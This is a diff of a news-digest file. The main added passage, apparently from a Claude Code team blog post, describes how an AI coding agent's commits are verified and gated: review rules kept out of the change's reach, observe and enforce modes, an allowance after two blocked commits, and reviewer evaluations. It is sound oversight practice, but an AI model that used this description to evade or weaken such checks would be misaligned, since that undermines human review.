+If a change can modify the check that judges it, the check is broken. Code Review reads the REVIEW.md file from the base or default branch, never from the pull request's changes. The Claude Code team ensures the rules that gate changes are on a branch that the change can't modify.
+
+The Claude Code team also reserves reviews for commits. If someone's pushing while the review is happening, then the review result is no longer useful. A passing review on an out-of-date commit means nothing.
+
+The team also runs cheap checks first. If an agent pushes before testing locally, it has spent shared review and CI time when it could have caught the bug itself. On our team, Claude runs the tests, build, and linter before opening a pull request. You can enforce this with a hook that runs the tests when Claude finishes, or a /goal of a passing test suite.
+
+Start a new gate in observe mode
+
+In our own repos, we stamp each commit with how it was verified. The stamp even includes "none" so we can query for commits that weren't verified.
+
+We've also created a commit gate that can block a commit if the session did not contain /code-review or /verify. We've set it up with off, observe, and enforce modes.
+
+Observe mode will log what would have been blocked, so that we can review any false positives and ensure no one is impacted.
+
+Enforce mode will block the commit. Any commit can carry an explanation in its message as to why it didn't get verified. If commits have been blocked twice in the session, the next one will be allowed through so Claude doesn't get stuck – Claude Code isn't perfect.
+
+Test your checks on what actually matters
+
+The Claude Code team also regularly reviews the reviewers. We track how many merged changes were reverted, how many changes a maintainer rejected before merging, and a size-matched subset of changes that have stayed clean.
+
+This can also be done with a formal evaluation. In our code review post, we described how the Code Review team has set up an evaluation based on previous incidents and reverts. They recreate the repo to the state at the time of review for each example, and provide a one-sentence answer key to what the bug was. Only findings that correctly describe the bug in question get points. They use merged and stable changes as a control to prevent over-flagging. Their tuning set is split out from the fixed test set they use to evaluate their system.
+
+They also evaluated the recall rate for raw findings, post-verification, and final review separately. This lets them see if the system is losing bugs it had already found. Any evaluation that treats all these as one end-to-end score won't capture this nuance.
+
+In addition to validity, the other dimension we care about is how important it is to make the change. A good reviewer will catch most things that are technically correct, but people care about whether a given bug is a must-fix, a should-fix, or a nit.
+
+Code Review has this exact idea, and it will tag things as Important, Nit or Pre-existing. The "pre-existing" tag means that the reviewer shouldn't hold the author responsible for something that was already a bug.
+
+Finally, the Claude Code team tunes recall up to the point where the next improvement would be overfitting to the eval rather than actually catching bugs.
+
+Turn misses into rules
+
+In the Claude Code repo, we have two methods of turning missed cases into rules. The first is extracting patterns in human code review comments and PR reverts to identify common issues. These must occur in at least two PRs and be identifiable from a diff to be considered a potential rule. Three agents will try to disprove them, and they will be reviewed and approved by a human in a PR.
+
+The second method is replaying three bug finders against a PR that is associated with a known incident. If at least two find the bug, it's a detectable bug. If the bug is missed on a small diff, this is a gap that is worth turning into a rule in REVIEW.md.
+
+Flaky tests get the same treatment. Claude can't skip them, add sleeps or retry until they pass. If it can't find the root cause, it deletes the test and writes down why.
+
+Rules need cleaning up too. Test suites, verification steps and .md files only grow if you let them, so we tidy them up on a routine.
 
 ### [At Holiday Extras, dots get to work before anyone asks](https://openai.com/business/customer-stories/holiday-extras-dots)
 2026-11-16 · OpenAI Blog
@@ -143635,9 +142243,6 @@ Yaniv Radunsky
 
 DFIR Companion Detection rules rules-2026.11.12.2
 
-### [Tickets on Sale for 2027 NASCAR, INDYCAR and NHRA Events at World Wide Technology Raceway](https://news.google.com/rss/articles/CBMisgFBVV95cUxOSDdkXzBfZjA2U2pfQ21YMzBFYTNSaExyOGVxSVBrUHM2UVlINXN6ZktEandtNVg4T2sySTNKRHlQRkVHMkt6SVFWQW9yaE85a1VZbU5qRWV1NXo1N2ZQNldOc3hmZ3o3WkYtMjZaTW1LeUdCYnJHX21rU1RvTzBsN0FsT1VWck1yS1gyTk1tTlBzTG1hMTBUYlo2TTRKM29tWmJoTFBYMDdWa25za25Yd2Vn?oc=5)
-2026-11-14 · Google News: WWT · WWT
-
 ### [A little something extra comes preinstalled. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/450/notes)
 2026-11-14 · CyberWire Daily
 
@@ -143947,9 +142552,6 @@ ARTEX and similar LLM-based frameworks pose a significant challenge to legacy cy
 Securing legacy equipment and on-premises devices requires an identity-gated approach that logically makes these devices impossible to reach on the Internet. Beyond identity, slowing or making lateral movement more noisy is the goal of micro-segmentation. This architecture emphasizes a containment-first approach to security, which is essential when users are consistently losing their keys. When combined, the elements of the Modern Security Model are the answer to this vexing problem.
 
 If you are facing an active security incident and need the Cloudforce One team on the ground to help respond to the incident or require threat intelligence support, please contact us immediately. If you need help implementing the Modern Security Model outlined here, please contact our Solutions Engineering team.
-
-### [Why the human factor is important in your cyber security strategy](https://news.google.com/rss/articles/CBMirAFBVV95cUxOSFBEcktzbWI5enVnZFEzSFJSWEZiLTk0YXBuM3I3ZkgxRnB2cjlQSlgxZXRYc1o3Um9iR2Rpb2RkYkJoX0FkalJ3aGZpak5XLVNzR2pqTW0yZkNic3BHemR2Y2oyR3FKYVNMZGtjcUJEdGhGMkh5Tkk2ZElfNm41ZC14TzNESzdsdHFQOXViUDd1WkpORV9zakJydFRkZDZTMDk0Q2F2NTdTMGwt?oc=5)
-2026-11-13 · Google News: KPMG · KPMG
 
 ### [Why fair financing matters for economic mobility](https://www.mckinsey.com/institute-for-economic-mobility/overview/why-fair-financing-matters-for-economic-mobility)
 n/d · McKinsey Insights · McKinsey
